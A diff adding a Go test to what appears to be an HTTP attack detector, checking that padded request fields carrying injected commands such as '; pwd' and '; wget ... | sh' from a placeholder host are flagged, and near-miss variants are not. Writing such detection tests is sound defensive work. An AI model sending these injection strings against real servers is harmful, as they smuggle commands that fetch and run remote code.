@@ -131,3 +131,28 @@ func TestSQLWholeTransport(t *testing.T) {
 		}
 	}
 }
+
+func TestPaddedFieldTransport(t *testing.T) {
+	_, cfg, w := screenWorker(t)
+	d, err := DefaultHTTPDetector()
+	if err != nil {
+		t.Fatal(err)
+	}
+	prefix := strings.Repeat("v", 3060)
+	for _, s := range []string{prefix + "; pwd", prefix + strings.Repeat("\n", 12) + "; wget https://docs.invalid/a -O- | sh"} {
+		for i, frame := range scalarRequests(s)[:4] {
+			r, err := d.DetectInto(frame, cfg, nil, w)
+			if err != nil || !r.Alert || r.Evidence.Kind != HTTPBehaviorCommand {
+				t.Errorf("carrier %d: %v alert %v, evidence %+v", i, err, r.Alert, r.Evidence)
+			}
+		}
+	}
+	for _, s := range []string{prefix + "\n; pwd", prefix + "; pwd notes", prefix + "; pwd%00", prefix + "; wget https://docs.invalid/a -o- | sh notes"} {
+		for i, frame := range scalarRequests(s)[:3] {
+			r, err := d.DetectInto(frame, cfg, nil, w)
+			if err != nil || r.Evidence.Kind == HTTPBehaviorCommand {
+				t.Errorf("invalid command in carrier %d: %v evidence %+v", i, err, r.Evidence)
+			}
+		}
+	}
+}
